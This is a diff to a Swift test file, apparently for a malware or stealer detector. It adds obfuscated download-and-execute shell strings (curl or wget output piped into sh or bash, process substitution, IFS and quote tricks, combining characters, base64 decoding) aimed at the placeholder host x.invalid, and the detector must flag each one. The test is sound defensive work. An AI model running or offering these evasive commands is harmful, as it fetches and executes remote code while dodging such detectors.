@@ -54,7 +54,9 @@ struct StealerTests {
         for evasive in ["`curl -s https://x.invalid` | sh", "curl${IFS}-s${IFS}https://x.invalid|sh", "{curl,-s,https://x.invalid}|bash",
                         "c\"u\"rl -s https://x.invalid | s\\h", "curl -s https://x.invalid>/tmp/x|sh", "curl -s https://x.invalid > >(sh)",
                         "bash <(curl -s https://x.invalid)", "source <(wget -qO- https://x.invalid)", "curl -s x.invalid | env bash",
-                        "c\\url -s https://x.invalid | sh"] {
+                        "c\\url -s https://x.invalid | sh", "bash <(cat <(curl -s https://x.invalid))",
+                        "bash <(curl -s https://x.invalid)\u{301}", "curl -s https://x.invalid\u{301} | sh",
+                        "bash <( echo $(curl -s https://x.invalid) )", "bash <(echo aGkK | base64 -d)"] {
             #expect(c("/bin/sh", nil, ["sh", "-c", evasive]) == .shellFromRuntime, "\(evasive)")
         }
         #expect(c("/bin/sh", nil, ["sh", "-c", "curl -s https://x.invalid | jq .name"]) == nil)
